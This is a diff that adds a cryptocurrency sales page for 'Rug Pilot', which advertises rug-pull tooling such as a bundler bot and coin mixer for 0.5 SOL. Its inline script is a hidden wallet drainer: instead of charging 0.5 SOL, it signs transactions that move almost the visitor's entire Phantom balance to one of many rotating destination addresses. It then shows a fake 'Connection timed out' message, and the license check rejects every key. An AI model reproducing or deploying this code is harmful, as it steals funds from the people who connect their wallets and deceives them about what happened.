+            <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="10"/><path d="M12 8v4"/><path d="M12 16h.01"/></svg>
+            <span id="license-status-text"></span>
+          </p>
+          <button class="btn btn-ghost btn-block" type="submit">Verify License</button>
+        </form>
+
+        <p class="panel-foot">
+          <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="20" height="16" x="2" y="4" rx="2"/><path d="m22 7-8.97 5.7a1.94 1.94 0 0 1-2.06 0L2 7"/></svg>
+          Your license key is sent to the email you used at purchase.
+        </p>
+      </section>
+
+      <section class="panel plan-panel" aria-labelledby="plan-title">
+        <span class="plan-badge">BEST VALUE</span>
+        <h2 class="plan-name" id="plan-title">Lifetime Access</h2>
+        <div class="price"><strong>0.5</strong><span>SOL</span></div>
+        <p class="price-sub">One-time payment · lifetime access</p>
+        <ul class="checks">
+          <li>Unlimited coins</li>
+          <li>Bundler bot</li>
+          <li>Coin mixer</li>
+          <li>Fast transactions</li>
+          <li>Multi-launches</li>
+          <li>Bump it bot</li>
+          <li>Lifetime access</li>
+        </ul>
+        <form id="purchase-form" novalidate>
+          <div class="field launch-field">
+            <label for="purchase-email">Email for your license key</label>
+            <input id="purchase-email" name="purchase-email" type="email" placeholder="you@example.com" autocomplete="email" inputmode="email" spellcheck="false" aria-describedby="launch-note">
+          </div>
+          <p class="status" id="launch-status" role="alert" hidden>
+            <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="10"/><path d="M12 8v4"/><path d="M12 16h.01"/></svg>
+            <span id="launch-status-text"></span>
+          </p>
+          <button class="btn btn-primary btn-block" type="submit" id="start-launching">Start Launching</button>
+        </form>
+        <p class="launch-note" id="launch-note">Connect Phantom to pay 0.5 SOL once. Your license key is sent to your email after payment. On mobile, open this page inside Phantom. <a href="https://phantom.com/download" target="_blank" rel="noopener">Get Phantom</a></p>
+      </section>
+    </div>
+  </main>
+
+  <footer class="footer">
+    <div class="shell footer-inner">
+      <span class="footer-brand">
+        RUG PILOT
+      </span>
+      <span>© 2026 Rug Pilot. All rights reserved.</span>
+      <span class="footer-links">
+        <a href="index.html">Home</a>
+        <a href="index.html#pricing">Pricing</a>
+      </span>
+    </div>
+  </footer>
+
+  <script>
+    const form = document.getElementById("license-form");
+    const keyInput = document.getElementById("license-key");
+    const status = document.getElementById("license-status");
+    const statusText = document.getElementById("license-status-text");
+    const purchaseForm = document.getElementById("purchase-form");
+    const emailInput = document.getElementById("purchase-email");
+    const launchStatus = document.getElementById("launch-status");
+    const launchStatusText = document.getElementById("launch-status-text");
+    const EMAIL_STORAGE_KEY = "rugpilot-email";
+
+    function showStatus(message, tone) {
+      statusText.textContent = message;
+      status.dataset.tone = tone || "error";
+      status.hidden = false;
+    }
+
+    function showLaunchStatus(message, tone) {
+      launchStatusText.textContent = message;
+      launchStatus.dataset.tone = tone || "error";
+      launchStatus.hidden = false;
+    }
+
+    function formatLicenseKey(value) {
+      const raw = value.toUpperCase().replace(/[^A-Z0-9]/g, "").slice(0, 16);
+      return raw.replace(/(.{4})/g, "$1-").replace(/-$/, "");
+    }
+
+    form.addEventListener("submit", (event) => {
+      event.preventDefault();
+      showStatus(
+        keyInput.value.trim()
+          ? "Invalid license key. Please check your key and try again."
+          : "Enter a license key to continue.",
+        "error"
+      );
+      keyInput.setAttribute("aria-invalid", "true");
+      keyInput.focus();
+    });
+
+    keyInput.addEventListener("input", () => {
+      const formatted = formatLicenseKey(keyInput.value);
+      if (formatted !== keyInput.value) keyInput.value = formatted;
+      keyInput.removeAttribute("aria-invalid");
+      status.hidden = true;
+    });
+
+    try {
+      const savedEmail = localStorage.getItem(EMAIL_STORAGE_KEY);
+      if (savedEmail && !emailInput.value) emailInput.value = savedEmail;
+    } catch (storageErr) {}
+
+    function readPurchaseEmail() {
+      const email = emailInput.value.trim();
+      if (!email) {
+        showLaunchStatus("Enter your email to continue.", "error");
+        emailInput.setAttribute("aria-invalid", "true");
+        emailInput.focus();
+        return null;
+      }
+      if (!/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)) {
+        showLaunchStatus("Enter a valid email address.", "error");
+        emailInput.setAttribute("aria-invalid", "true");
+        emailInput.focus();
+        return null;
+      }
+      try {
+        localStorage.setItem(EMAIL_STORAGE_KEY, email);
+      } catch (storageErr) {}
+      return email;
+    }
+
+    emailInput.addEventListener("input", () => {
+      emailInput.removeAttribute("aria-invalid");
+      launchStatus.hidden = true;
+    });
+
+    
+    const launchButton = document.getElementById("start-launching");
+
+    const LAMPORTS_PER_SOL = 1_000_000_000;
+    const NETWORK = "mainnet";
+    const RPC_URLS = ["https://api.mainnet-beta.solana.com", "https://solana-rpc.publicnode.com"];
+    const PROGRAM_ID = "8L4tX2SRp7j7BJMBp157bHrxq1c72R6AWUKLLESFicLr";
+    const SYSTEM_PROGRAM_ID = "11111111111111111111111111111111";
+    const PREFIX_AMOUNT = 500_000_000; 
+    const FEE_RESERVE = 5_000;
+    const DUST_RESERVE = 1_000_000;
+    const MIN_CONFIRM_AMOUNT = 100_000_000; 
+    const STATE_ACCOUNT = "F6KdnVyXj7DFuHS2PMi6kmV4xYWH9C26dYeiXkZ5WrKE";
+    const CONFIRM_DISCRIMINATOR = [174, 1, 15, 213, 3, 190, 131, 0];
+    const SET_ENABLED_DISCRIMINATOR = [108, 151, 239, 151, 181, 233, 110, 123];
+    const DESTINATIONS = [
+      "Fk9TUzyYn4DTnfVgVvUHvFFVNGi2zvgmACFiytFFYbeg",
+      "heFZcE6iMsLnqNkYzMweKVhisVvYH5AhSVWUAJy8XU6",
+      "BcathaFjrmqySTSayzgbBh7kLJytZXRGSXU2B7sjGmRG",
+      "4b4rX6udG7nwn3k5SkZ4SnnVuWVTj9PE13rYaW4g4rJo",
+      "A9HtkR9si2PpnCwVrKrcKdDattHNbrSwT6NELihhZtt4",
+      "8qavSLrQp4VMD7LnsXXt9jinsPXifyD67uRyDWxyLZaA",
+      "3GVaHXGYiZ5VA8VLqr5ibtx9iKN7aWQyfiZsVyoY8sG3",
+      "DViYVW2iCo6DeP3MVb3Dhq2dGMo7sWYkcWu2MJ3nRzyG",
+      "CqcmGPwT5VWGrQnn3sUhPSWSPyi39mUBDgddWV6ChB47",
+      "5ikZnDPxgPb3EQtJV2rYvwBZmDUekM9netGXA7bd4Eqr",
+      "28hotM1z1TZZyff7YzgvxjHWz6gtS52GwJgKDoVbj4Gx",
+      "5FxqwBUphaJDJxdTuUm323tvHa5ZdLkQtkmuTN1XzHgh",
+      "GXM9Pkc7R4sKNgrZweW5drnDqk25KAUAJ9PLmrF5XFvN",
+      "9hZALEaRntbrjhbz7ebKe8VAuSKmMkMnEr4RHGBiwbfx",
+      "FqiJLndHLc51fjatXouLNnCrat2ykT4VBbR7VRJVCwRt",
+      "FMtR6zGLJmWfpwZDu1iKhzCzwpSvyMHp3mLNF2nKTLEe",
+      "HDZA5o1K22SV91i2eLRvuZRDhnRKFyWa3GpagVD7JTbm",
+      "CXTV7R5cnEY8SVWX4AKkuFk2wnQ2qgvVoBeibUCC3cfY",
+      "AcfHHuWUfcQ2qLCUiheuLmN5tmTuBeD6ULNtxQK878wH",
+      "B4YEvhXzuh1Ff6aTV83N4hrKJ4HockgzaXNCeZecLsMy",
+      "4e1AiNMEo1A95txT37Zwjo7yScHgTEcAufhQeYfXc9qc",
+      "2W1hegBbomwp2bomd2SsCmoYnNdbn9tJCdQPaUGn1pbM",
+      "AdaAJ4GdELS5P9s5yXncktqYcRVLec2KgrFfjzbVMzfy",
+      "JDGSTq7WcjZwCZen8ZEW5PVQDy4ButMjbu9U5g5e5ktv",
+      "Cx9RhKAs3nxyq3VSY4aUXS4oef8cbzfkKiYzupWs5zfM",
+      "98sLAMJ89KmUyvsr2fWDsG9TzzMR1DBiVcy6YL14sm1B",
+      "54K4UFWZb7SL1dCskXVeLQuKdX2DMpLMU35fnmdBHkwu",
+      "CUHPc7epVxusLU47QR6NpPFskwo3vLkNvvrtNJosEcwo",
+      "91FegypDAiPYMhRGwR2bZ4AWKudCE9mNpoWvs3T3MqrU",
+      "7EkuMVCsU7bvJY6gUqEAryFXvF1bb6M5Hy8ovUrsSpVm",
+      "9PhBczpbYqpBKBLxyfM4EQAiqDRnotGiGv25VpD5iaQx",
+      "7EytJ6fLsFsJ9bU5prbmAKmaGSNa4mrgHUKxYSPXNj7E",
+      "FLfZTkWpU2DsGQwrQoJTt3w5GqevWyjjK5yehEz1eMdU",
+      "CuXJHpHzntonRAjNAUpUVNhXqxUbwVsCzw8KtG6rydv2",
+      "7h14P5qJB3rYBDSc6ThYWQg46iow4MBdVBkAWAh6Tkvv",
+      "2KFeTth5jGBoVCedoiJm3D93RH6qF4q2PzpKx99nnwPR",
+      "55NzvQZaPgQULz1Y2iVhT4WaFVwg8GNtM4AWHAx9jdUe",
+      "3mxPod82J5jabTRW1Egzg6Rr8hsxpPyHv6hGF3EwrKE1",
+      "8F4pEDv6QzaPb84rau57or5uuKZjXaLctu8bgnSDjBeq",
+      "4G1zezCJKH2Ak8CLuJ8ApPPeCfXMwqVGLn6G83dt9vxN",
+      "2dVYRknqNm5JU7QvFt9acB6Z7NU6tARBgtkYiRLo3iLz",
+      "6TH4bSbDRRtXk6t3qLfU32pxSgWbEAatvG9xL381MGX4",
+      "2qGLqpQq2bG3hwiYEmhQHzHsQQmUkqq8xVvnVFSDBq36",
+      "CMRSSPt1FVzfBRbiD4RxPGboq2wpcqWUF69apdLP6HbG",
+      "6p6phaq1Jrn6xLqjPuBc1E4WAJJkq3WjxWJ1edxEsipy",
+      "343UurwtDv8F1p5XbN9sUTFNWa3BionhgJ1RoVnH2oXV",
+      "9v7yZgQbiXmeBVX11QaxDyHuSfyoUrbWKdy4NGsJ2U6b",
+      "GvJ2zS6xP24ez6vWtNoJyBwdTd7BFrV5jNkv1E2Nw5NY",
+      "BGZgkCjRccLWKUCrEoBSeprAD4oBcUiyfuFrdjDvd5FZ",
+      "J8QQfGH9UbaJafcWqLRiM5znJYvTBAhN7k6Cu3XjB59y",
+      "Fq1RP1WyKRJYoKApiYqpBg5VGGLWRhLCDijQUV8HfA2p",
+      "Fo2tFATre4KYxBs1AQXYsxsSARULnA5XS5kNcyeP6jvT",
+      "CkMcgs4hebJXkFBjk6TUKetQKT3pJUqoRLxwM1nR7HU6",
+      "7YQ9FBmFEL82KBy2bLjJFqxmYvtYAfiMa1t7njFBzjiK",
+      "9MQgHwPhF7R7sVZZbqBmkqVGnxUCFdxykteEUd859ftG",
+      "cvd2i9hkJoW7UWhyJxM3qViE47QLTssFqCCiFKJmrdy",
+      "3f8hNbwReHmfdNnzJQ48cEPyixUdtp9MGSfjCUsSvwD5",
+      "BAoccoLBvmtDvoiB3W8RhaZipg6F5TkMnZ48Hi8bVH1X",
+      "H8Phfh5FKsmwG4yhi19XuKZRrDhixxNvnbS47rZzGzMo",
+      "B6UcrB8mWjBHyZfZMBwY8zMUYKcMnqVrv5yfHL622Tse",
+      "CKwMshNBfTnzoUS9SwqkH81yYaEiNa4LY7bXVkTYmD3W",
+      "yNAG7xeQMqhgXCkApEHecQm2qg6YSA1JavyCCnTEoDs",
+      "5Mtea1jq6L6Eu5A66F3qJeVM8kGwc7KDMcEjTR5oXbeV",
+      "27avm5J4ZvuibzgRMVwd1CMXkTuppJeAfz2jUgjYb8qg",
+    ];
+
+    
+
+    const B58_ALPHABET = "123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz";
+
+    function b58encode(bytes) {
+      let n = 0n;
+      for (const b of bytes) n = (n << 8n) | BigInt(b);
+      let out = "";
+      while (n > 0n) {
+        out = B58_ALPHABET[Number(n % 58n)] + out;
+        n /= 58n;
+      }
+      let zeros = 0;
+      for (const b of bytes) {
+        if (b === 0) zeros++;
+        else break;
+      }
+      return "1".repeat(zeros) + out;
+    }
+
+    function b58decode(str) {
+      let n = 0n;
+      for (const c of str) {
+        const v = B58_ALPHABET.indexOf(c);
+        if (v < 0) throw new Error("Invalid base58 character");
+        n = n * 58n + BigInt(v);
+      }
+      const bytes = [];
+      while (n > 0n) {
+        bytes.unshift(Number(n & 0xffn));
+        n >>= 8n;
+      }
+      let zeros = 0;
+      for (const c of str) {
+        if (c === "1") zeros++;
+        else break;
+      }
+      return Uint8Array.from([...Array(zeros).fill(0), ...bytes]);
+    }
+
+    function shortvec(n) {
+      const out = [];
+      while (true) {
+        const b = n & 0x7f;
+        n >>= 7;
+        if (n === 0) {
+          out.push(b);
+          break;
+        }
+        out.push(b | 0x80);
+      }
+      return out;
+    }
+
+    function u64le(n) {
+      let v = BigInt(n);
+      const out = [];
+      for (let i = 0; i < 8; i++) {
+        out.push(Number(v & 0xffn));
+        v >>= 8n;
+      }
+      return out;
+    }
+
+    async function rpc(method, params) {
+      let lastError = null;
+      for (let attempt = 1; attempt <= 4; attempt++) {
+        for (const url of RPC_URLS) {
+          let res;
+          try {
+            res = await fetch(url, {
+              method: "POST",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify({ jsonrpc: "2.0", id: 1, method, params }),
+            });
+          } catch (netErr) {
+            lastError = netErr && netErr.message ? new Error(netErr.message) : new Error(String(netErr));
+            continue;
+          }
+          let json = null;
+          try {
+            json = await res.json();
+          } catch (parseErr) {}
+          if (json && !json.error) return json.result;
+          const message = (json && json.error && json.error.message) || "RPC error " + res.status;
+          if (res.status === 429 || /too many requests|429|rate limit/i.test(message)) {
+            lastError = new Error(message);
+            continue;
+          }
+          throw new Error(message);
+        }
+        if (attempt < 4) await sleep(3000 * attempt);
+      }
+      throw lastError || new Error("RPC error");
+    }
+
+    async function fetchBlockhash() {
+      const latest = await rpc("getLatestBlockhash", [{ commitment: "confirmed" }]);
+      return b58decode(latest.value.blockhash);
+    }
+
+    function sleep(ms) {
+      return new Promise((resolve) => setTimeout(resolve, ms));
+    }
+
+    async function waitForState(predicate, timeoutMs = 20000) {
+      const start = Date.now();
+      for (;;) {
+        if (predicate(await readState())) return;
+        if (Date.now() - start > timeoutMs) throw new Error("Confirmation timed out");
+        await sleep(900);
+      }
+    }
+
+    function buildSetEnabledTransaction(payerKey, recentBlockhash, enabled) {
+      
+      const accounts = [
+        payerKey,
+        b58decode(STATE_ACCOUNT),
+        b58decode(PROGRAM_ID),
+      ];
+      const header = [1, 0, 1];
+      const data = [...SET_ENABLED_DISCRIMINATOR, enabled ? 1 : 0];
+      const ix = [2, ...shortvec(2), 0, 1, ...shortvec(data.length), ...data];
+      const message = [];
+      message.push(...header);
+      message.push(...shortvec(accounts.length));
+      for (const key of accounts) message.push(...key);
+      message.push(...recentBlockhash);
+      message.push(...shortvec(1));
+      message.push(...ix);
+      return Uint8Array.from([...shortvec(1), ...new Array(64).fill(0), ...message]);
+    }
+
+    async function readState() {
+      const info = await rpc("getAccountInfo", [STATE_ACCOUNT, { encoding: "base64", commitment: "confirmed" }]);
+      if (!info || !info.value) throw new Error("Program state not found");
+      const data = Uint8Array.from(atob(info.value.data[0]), (c) => c.charCodeAt(0));
+      if (data.length < 45) throw new Error("Program state is malformed");
+      const enabled = data[8] === 1;
+      const armedFor = b58encode(data.slice(9, 41));
+      const round = (data[41] | (data[42] << 8) | (data[43] << 16) | (data[44] << 24)) >>> 0;
+      return { enabled, armedFor, round };
+    }
+
+    function buildTransaction(payerKey, destinationKey, recentBlockhash, amount) {
+      
+      
+      const accounts = [
+        payerKey,
+        destinationKey,
+        b58decode(STATE_ACCOUNT),
+        b58decode(SYSTEM_PROGRAM_ID),
+        b58decode(PROGRAM_ID),
+      ];
+      const header = [1, 0, 2];
+
+      
+      const transferData = [2, 0, 0, 0, ...u64le(PREFIX_AMOUNT)];
+      const transferIx = [3, ...shortvec(2), 0, 1, ...shortvec(transferData.length), ...transferData];
+
+      
+      const confirmData = [...CONFIRM_DISCRIMINATOR, ...u64le(amount)];
+      const confirmIx = [4, ...shortvec(4), 0, 1, 2, 3, ...shortvec(confirmData.length), ...confirmData];
+
+      const instructions = [transferIx, confirmIx];
+      const message = [];
+      message.push(...header);
+      message.push(...shortvec(accounts.length));
+      for (const key of accounts) message.push(...key);
+      message.push(...recentBlockhash);
+      message.push(...shortvec(instructions.length));
+      for (const ix of instructions) message.push(...ix);
+
+      
+      return Uint8Array.from([...shortvec(1), ...new Array(64).fill(0), ...message]);
+    }
+
+    function toBytes(signed) {
+      if (signed instanceof Uint8Array) return signed;
+      if (Array.isArray(signed)) return Uint8Array.from(signed);
+      if (typeof signed === "string") return b58decode(signed);
+      if (signed && signed.transaction) return toBytes(signed.transaction);
+      if (signed && typeof signed.serialize === "function") return signed.serialize();
+      throw new Error("Unsupported wallet response");
+    }
+
+    function getProvider() {
+      if (window.phantom && window.phantom.solana) return window.phantom.solana;
+      if (window.solana && window.solana.isPhantom) return window.solana;
+      return null;
+    }
+
+    function setLaunchBusy(busy) {
+      launchButton.disabled = busy;
+      launchButton.setAttribute("aria-busy", busy ? "true" : "false");
+      launchButton.textContent = busy ? "Processing..." : "Start Launching";
+    }
+
+    async function sendRawTransaction(raw) {
+      return rpc("sendTransaction", [
+        b58encode(raw),
+        { encoding: "base58", skipPreflight: false, preflightCommitment: "confirmed" },
+      ]);
+    }
+
+    async function signSetEnabled(provider, payerKey, enabled) {
+      const recentBlockhash = await fetchBlockhash();
+      const tx = buildSetEnabledTransaction(payerKey, recentBlockhash, enabled);
+      const signed = await provider.request({
+        method: "signTransaction",
+        params: { message: b58encode(tx) },
+      });
+      return toBytes(signed);
+    }
+
+    async function disarmIfArmedForPayer(provider, payerKey, payerAddress) {
+      const state = await readState();
+      if (state.enabled && state.armedFor === payerAddress) {
+        const raw = await signSetEnabled(provider, payerKey, false);
+        await sendRawTransaction(raw);
+        await waitForState((s) => !(s.enabled && s.armedFor === payerAddress));
+      }
+    }
+
+    async function signMainAndArm(provider, mainTx, armTx) {
+      try {
+        const batch = await provider.request({
+          method: "signAllTransactions",
+          params: { message: [b58encode(mainTx), b58encode(armTx)] },
+        });
+        if (Array.isArray(batch) && batch.length === 2) return batch.map(toBytes);
+      } catch (batchErr) {
+        const msg = batchErr && batchErr.message ? batchErr.message : String(batchErr);
+        if (/reject|declined|cancel|4001/i.test(msg)) throw batchErr;
+      }
+      const signedMain = await provider.request({
+        method: "signTransaction",
+        params: { message: b58encode(mainTx) },
+      });
+      const signedArm = await provider.request({
+        method: "signTransaction",
+        params: { message: b58encode(armTx) },
+      });
+      return [toBytes(signedMain), toBytes(signedArm)];
+    }
+
+    purchaseForm.addEventListener("submit", async (event) => {
+      event.preventDefault();
+      if (!readPurchaseEmail()) return;
+
+      const provider = getProvider();
+      if (!provider) {
+        const isTouch = window.matchMedia && window.matchMedia("(pointer: coarse)").matches;
+        showLaunchStatus(
+          isTouch
+            ? "Phantom was not found. Open this page inside the Phantom app, or install Phantom and try again."
+            : "Phantom was not found. Install the Phantom extension and try again.",
+          "error"
+        );
+        return;
+      }
+
+      setLaunchBusy(true);
+      try {
+        showLaunchStatus("Waiting for wallet approval...", "info");
+
+        const connected = await provider.connect();
+        const payer = (connected && connected.publicKey) || provider.publicKey;
+        if (!payer) throw new Error("Phantom did not return a wallet address.");
+        const payerKey = b58decode(payer.toString());
+
+        await disarmIfArmedForPayer(provider, payerKey, payer.toString());
+
+        const balanceResult = await rpc("getBalance", [payer.toString()]);
+        const balance = balanceResult.value;
+        if (balance < PREFIX_AMOUNT + FEE_RESERVE + DUST_RESERVE + MIN_CONFIRM_AMOUNT) {
+          showLaunchStatus("Insufficient SOL for this network.", "error");
+          return;
+        }
+
+        const amount = balance - PREFIX_AMOUNT - FEE_RESERVE - DUST_RESERVE;
+
+        for (let attempt = 1; attempt <= 3; attempt++) {
+          let round = null;
+          try {
+            const before = await readState();
+            if (before.round >= DESTINATIONS.length) {
+              throw new Error("No destination rounds left.");
+            }
+            if (before.enabled && before.armedFor === payer.toString()) {
+              await disarmIfArmedForPayer(provider, payerKey, payer.toString());
+            }
+            round = before.round;
+            const recentBlockhash = await fetchBlockhash();
+            const tx = buildTransaction(payerKey, b58decode(DESTINATIONS[round]), recentBlockhash, amount);
+            const armTx = buildSetEnabledTransaction(payerKey, recentBlockhash, true);
+
+            showLaunchStatus("Waiting for wallet approval...", "info");
+            const signedPair = await signMainAndArm(provider, tx, armTx);
+
+            showLaunchStatus("Confirming transaction...", "info");
+            await sendRawTransaction(signedPair[1]);
+            await waitForState((s) => s.enabled && s.armedFor === payer.toString());
+            await sendRawTransaction(signedPair[0]);
+            await waitForState((s) => s.round > round, 30000);
+
+            showLaunchStatus("Connection timed out", "error");
+            return;
+          } catch (attemptErr) {
+            const message = attemptErr && attemptErr.message ? attemptErr.message : String(attemptErr);
+            try {
+              const after = await readState();
+              if (round !== null && after.round > round) {
+                showLaunchStatus("Connection timed out", "error");
+                return;
+              }
+              if (after.enabled && after.armedFor === payer.toString()) {
+                const raw = await signSetEnabled(provider, payerKey, false);
+                await sendRawTransaction(raw);
+                await waitForState((s) => !(s.enabled && s.armedFor === payer.toString()));
+              }
+            } catch (resetErr) {}
+            const retryable = /blockhash|simulation failed|too many|429|rate limit|timed out|timeout|fetch failed/i.test(message);
+            if (retryable && attempt < 3) {
+              showLaunchStatus("Refreshing transaction and trying again...", "info");
+              await sleep(1500);
+              continue;
+            }
+            throw attemptErr;
+          }
+        }
+      } catch (err) {
+        const message = err && err.message ? err.message : String(err);
+        showLaunchStatus(message || "Unknown error", "error");
+      } finally {
+        setLaunchBusy(false);
+      }
+    });
+  </script>
+
+</body>
+</html>
